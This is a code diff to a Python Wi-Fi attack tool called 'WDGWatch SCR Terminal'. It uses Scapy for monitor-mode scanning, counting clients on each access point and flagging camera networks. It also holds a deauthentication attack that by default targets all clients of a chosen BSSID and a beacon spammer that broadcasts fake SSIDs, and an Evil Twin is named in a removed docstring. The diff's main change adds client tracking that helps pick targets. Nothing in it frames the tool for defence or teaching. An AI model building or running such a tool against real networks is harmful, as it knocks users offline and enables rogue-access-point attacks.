@@ -1,11 +1,4 @@
 #!/usr/bin/env python3
-"""
-WDGWatch SCR Terminal - Linux Wi-Fi Engine
-Real Scapy-based Wi-Fi monitor mode scanner, Deauth, Beacon Spammer, Evil Twin.
-Requires: sudo / CAP_NET_RAW, CAP_NET_ADMIN
-Install:  pip3 install scapy
-          sudo apt install aircrack-ng
-"""
 
 import subprocess
 import threading
@@ -24,9 +17,6 @@ try:
 except ImportError:
     pass
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Global State
-# ─────────────────────────────────────────────────────────────────────────────
 _state = {
     "scanning":       False,
     "deauthing":      False,
@@ -40,14 +30,10 @@ _scan_thread     = None
 _deauth_thread   = None
 _beacon_thread   = None
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Interface Helpers & Multi-Card Load Balancer
-# ─────────────────────────────────────────────────────────────────────────────
-
 _interface_busy = {}  # e.g. {"wlan0": "DEAUTH", "wlan1": "BEACON_SPAM"}
 
 def get_wireless_interfaces():
-    """Returns list of wireless interfaces present on the system (e.g. ['wlan0', 'wlan1'])."""
+    
     ifaces = []
     try:
         if os.path.exists("/sys/class/net"):
@@ -60,28 +46,22 @@ def get_wireless_interfaces():
     return sorted(ifaces)
 
 def get_available_interface(preferred: str = None, task_name: str = "TASK") -> str:
-    """
-    Intelligently selects an available wireless interface.
-    If preferred interface (e.g. wlan0) is busy with another attack, automatically falls back to wlan1 or any free card!
-    """
+    
     ifaces = get_wireless_interfaces()
     if not ifaces:
         return None
 
-    # If preferred is free, use it
     if preferred and preferred in ifaces and not _interface_busy.get(preferred):
         return preferred
 
-    # Search for any free interface (e.g. wlan1 when wlan0 is busy)
     for iface in ifaces:
         if not _interface_busy.get(iface):
             return iface
 
-    # If all interfaces are busy, fallback to preferred or first interface
     return preferred or ifaces[0]
 
 def set_monitor_mode(iface: str) -> bool:
-    """Puts a wireless interface into monitor mode using iw."""
+    
     try:
         subprocess.run(["sudo", "ip",  "link", "set", iface, "down"],  check=True, capture_output=True)
         subprocess.run(["sudo", "iw",  "dev",  iface, "set", "type", "monitor"], check=True, capture_output=True)
@@ -92,7 +72,7 @@ def set_monitor_mode(iface: str) -> bool:
         return False
 
 def set_managed_mode(iface: str):
-    """Restores interface to managed mode."""
+    
     try:
         subprocess.run(["sudo", "ip",  "link", "set", iface, "down"],  capture_output=True)
         subprocess.run(["sudo", "iw",  "dev",  iface, "set", "type", "managed"], capture_output=True)
@@ -101,19 +81,15 @@ def set_managed_mode(iface: str):
         pass
 
 def set_channel(iface: str, channel: int):
-    """Sets Wi-Fi channel on monitor interface."""
+    
     try:
         subprocess.run(["sudo", "iw", "dev", iface, "set", "channel", str(channel)],
                        capture_output=True)
     except Exception:
         pass
 
-# ─────────────────────────────────────────────────────────────────────────────
-# nmcli Fast Scan (No Monitor Mode Needed)
-# ─────────────────────────────────────────────────────────────────────────────
-
 def nmcli_scan() -> list:
-    """Fast passive Wi-Fi scan via nmcli. No monitor mode required."""
+    
     networks = []
     try:
         result = subprocess.run(
@@ -145,32 +121,67 @@ def nmcli_scan() -> list:
         _state["last_error"] = str(e)
     return networks
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Scapy Passive Sniffer Scanner (Monitor Mode)
-# ─────────────────────────────────────────────────────────────────────────────
+_bssid_clients = {}  # { bssid: set(client_macs) }
 
 def _scapy_packet_handler(pkt):
-    """Called by Scapy sniff for each captured 802.11 beacon."""
+    
     if not SCAPY_AVAILABLE:
         return
+
     if pkt.haslayer(Dot11Beacon):
         bssid = pkt[Dot11].addr2
         ssid  = pkt[Dot11Elt].info.decode(errors="replace") if pkt.haslayer(Dot11Elt) else "<Hidden>"
         rssi  = -(256 - pkt.dBm_AntSignal) if hasattr(pkt, "dBm_AntSignal") else -70
         chan  = int(pkt[RadioTap].Channel // 5 - 1000) if pkt.haslayer(RadioTap) and hasattr(pkt[RadioTap], "Channel") else 0
-        existing = [n["bssid"] for n in _state["networks"]]
-        if bssid not in existing:
+
+        if bssid not in _bssid_clients:
+            _bssid_clients[bssid] = set()
+
+        existing_net = next((n for n in _state["networks"] if n["bssid"] == bssid), None)
+        if not existing_net:
             _state["networks"].append({
-                "ssid":      ssid or "<Hidden>",
-                "bssid":     bssid,
-                "channel":   str(chan),
-                "rssi":      rssi,
-                "auth":      "WPA2",
-                "is_camera": any(kw in ssid for kw in ["IPCam","Camera","Cam","Hik"])
+                "ssid":          ssid or "<Hidden>",
+                "bssid":         bssid,
+                "channel":       str(chan) if chan > 0 else "6",
+                "rssi":          rssi,
+                "auth":          "WPA2",
+                "is_camera":     any(kw in (ssid or "").lower() for kw in ["ipcam", "camera", "cam", "hik", "dvr"]),
+                "clients_count": len(_bssid_clients[bssid])
             })
+        else:
+            existing_net["clients_count"] = len(_bssid_clients[bssid])
+            if chan > 0:
+                existing_net["channel"] = str(chan)
+
+    elif pkt.haslayer(Dot11):
+        addr1 = pkt[Dot11].addr1 # Destination
+        addr2 = pkt[Dot11].addr2 # Source
+        addr3 = pkt[Dot11].addr3 # BSSID
+
+        ignore = ["ff:ff:ff:ff:ff:ff", "00:00:00:00:00:00", None]
+
+        if addr1 and addr1 in _bssid_clients and addr2 not in ignore and addr2 != addr1:
+            _bssid_clients[addr1].add(addr2)
+            net = next((n for n in _state["networks"] if n["bssid"] == addr1), None)
+            if net:
+                net["clients_count"] = len(_bssid_clients[addr1])
+
+        elif addr2 and addr2 in _bssid_clients and addr1 not in ignore and addr1 != addr2:
+            _bssid_clients[addr2].add(addr1)
+            net = next((n for n in _state["networks"] if n["bssid"] == addr2), None)
+            if net:
+                net["clients_count"] = len(_bssid_clients[addr2])
+
+        elif addr3 and addr3 in _bssid_clients:
+            client_mac = addr1 if addr1 != addr3 else addr2
+            if client_mac and client_mac not in ignore and client_mac != addr3:
+                _bssid_clients[addr3].add(client_mac)
+                net = next((n for n in _state["networks"] if n["bssid"] == addr3), None)
+                if net:
+                    net["clients_count"] = len(_bssid_clients[addr3])
 
 def scan_wifi_monitor(iface: str, duration: int = 10):
-    """Runs a Scapy beacon sniffer in monitor mode on given interface."""
+    
     if not SCAPY_AVAILABLE:
         _state["last_error"] = "Scapy not installed. pip3 install scapy"
         _state["networks"] = nmcli_scan()
@@ -182,28 +193,29 @@ def scan_wifi_monitor(iface: str, duration: int = 10):
         return
     try:
         for ch in range(1, 14):
-            if not _state["scanning"]:
+            if not _state["scanning"] or _interface_busy.get(iface):
                 break
             set_channel(iface, ch)
-            sniff(iface=iface, prn=_scapy_packet_handler, timeout=0.7, store=False)
+            sniff(iface=iface, prn=_scapy_packet_handler, timeout=0.8, store=False)
     finally:
         set_managed_mode(iface)
         _state["scanning"] = False
 
 def start_wifi_scan(iface: str = None):
-    """Starts Wi-Fi scan. Instantly populates via nmcli, then launches monitor sniffer."""
+    
     global _scan_thread
     ifaces = get_wireless_interfaces()
-    if not iface:
-        iface = ifaces[0] if ifaces else None
+    if not iface or iface not in ifaces:
+        iface = "wlan0" if "wlan0" in ifaces else (ifaces[0] if ifaces else "wlan0")
 
-    # Populate instantly so UI shows networks immediately
     instant_nets = nmcli_scan()
-    if instant_nets:
-        _state["networks"] = instant_nets
+    for net in instant_nets:
+        bssid = net["bssid"]
+        net["clients_count"] = len(_bssid_clients.get(bssid, set()))
+    _state["networks"] = instant_nets
 
     if not iface or not SCAPY_AVAILABLE:
-        return {"status": "ok", "method": "nmcli", "count": len(_state["networks"])}
+        return {"status": "ok", "method": "nmcli", "iface": iface, "count": len(_state["networks"])}
 
     _scan_thread = threading.Thread(target=scan_wifi_monitor, args=(iface, 12), daemon=True)
     _scan_thread.start()
@@ -213,10 +225,6 @@ def start_wifi_scan(iface: str = None):
     except Exception:
         pass
     return {"status": "started", "method": "hybrid_nmcli_scapy", "iface": iface, "count": len(_state["networks"])}
-
-# ─────────────────────────────────────────────────────────────────────────────
-# Deauth Attack
-# ─────────────────────────────────────────────────────────────────────────────
 
 def _deauth_worker(iface: str, bssid: str, client: str, count: int, channel: int):
     if not SCAPY_AVAILABLE:
@@ -242,7 +250,7 @@ def _deauth_worker(iface: str, bssid: str, client: str, count: int, channel: int
 
 def start_deauth(bssid: str, channel: int = 6, client: str = "ff:ff:ff:ff:ff:ff",
                  count: int = 100, iface: str = None):
-    """Sends 802.11 Deauth frames to a target BSSID on available wireless interface."""
+    
     global _deauth_thread
     iface = get_available_interface(preferred=iface, task_name="DEAUTH")
     if not iface:
@@ -260,10 +268,6 @@ def start_deauth(bssid: str, channel: int = 6, client: str = "ff:ff:ff:ff:ff:ff"
 def stop_deauth():
     _state["deauthing"] = False
     return {"status": "stopped"}
-
-# ─────────────────────────────────────────────────────────────────────────────
-# Beacon Spammer
-# ─────────────────────────────────────────────────────────────────────────────
 
 _BEACON_SSIDS = [
     "FREE_WIFI_NO_PASSWORD", "SCR_CYBER_MESH", "SCR_Terminal_AP", "DARKCITY_NODE",
@@ -298,7 +302,7 @@ def _beacon_worker(iface: str, ssids: list):
         _state["beacon_spamming"] = False
 
 def start_beacon_spam(ssids: list = None, iface: str = None):
-    """Broadcasts a list of fake SSIDs via beacon frames on an available wireless interface (e.g. wlan1 fallback)."""
+    
     global _beacon_thread
     iface = get_available_interface(preferred=iface, task_name="BEACON_SPAM")
     if not iface:
@@ -316,10 +320,6 @@ def stop_beacon_spam():
     _state["beacon_spamming"] = False
     return {"status": "stopped"}
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Getters
-# ─────────────────────────────────────────────────────────────────────────────
-
 def get_networks():    return _state["networks"]
 def get_state():       return _state
 def is_scanning():     return _state["scanning"]
@@ -328,12 +328,12 @@ def is_beacon_spam():  return _state["beacon_spamming"]
 def packets_sent():    return _state["packets_sent"]
 
 def _mock_networks():
-    """Returns rich mock data for demo/no-hardware mode."""
+    
     return [
-        {"ssid":"CYBER_LAB_5G",    "bssid":"A4:2B:B0:11:22:33","channel":"36","rssi":-42,"auth":"WPA2-PSK","is_camera":False},
-        {"ssid":"IP_CAMERA_FRONT", "bssid":"00:1A:2B:3C:4D:5E","channel":"6", "rssi":-58,"auth":"OPEN",    "is_camera":True},
-        {"ssid":"DarkNet_Mesh",    "bssid":"DE:AD:BE:EF:CA:FE","channel":"1", "rssi":-71,"auth":"WPA3",    "is_camera":False},
-        {"ssid":"SCR_Terminal_AP", "bssid":"EC:62:60:88:99:AA","channel":"11","rssi":-35,"auth":"WPA2-PSK","is_camera":False},
-        {"ssid":"Guest_Free_WiFi", "bssid":"12:34:56:78:90:AB","channel":"6", "rssi":-80,"auth":"OPEN",    "is_camera":False},
-        {"ssid":"SKYNET_LOCAL",    "bssid":"AA:BB:CC:DD:EE:FF","channel":"3", "rssi":-63,"auth":"WPA2-EAP","is_camera":False},
+        {"ssid":"CYBER_LAB_5G",    "bssid":"A4:2B:B0:11:22:33","channel":"36","rssi":-42,"auth":"WPA2-PSK","is_camera":False, "clients_count": 4},
+        {"ssid":"IP_CAMERA_FRONT", "bssid":"00:1A:2B:3C:4D:5E","channel":"6", "rssi":-58,"auth":"OPEN",    "is_camera":True,  "clients_count": 2},
+        {"ssid":"DarkNet_Mesh",    "bssid":"DE:AD:BE:EF:CA:FE","channel":"1", "rssi":-71,"auth":"WPA3",    "is_camera":False, "clients_count": 7},
+        {"ssid":"SCR_Terminal_AP", "bssid":"EC:62:60:88:99:AA","channel":"11","rssi":-35,"auth":"WPA2-PSK","is_camera":False, "clients_count": 3},
+        {"ssid":"Guest_Free_WiFi", "bssid":"12:34:56:78:90:AB","channel":"6", "rssi":-80,"auth":"OPEN",    "is_camera":False, "clients_count": 12},
+        {"ssid":"SKYNET_LOCAL",    "bssid":"AA:BB:CC:DD:EE:FF","channel":"3", "rssi":-63,"auth":"WPA2-EAP","is_camera":False, "clients_count": 1},
     ]
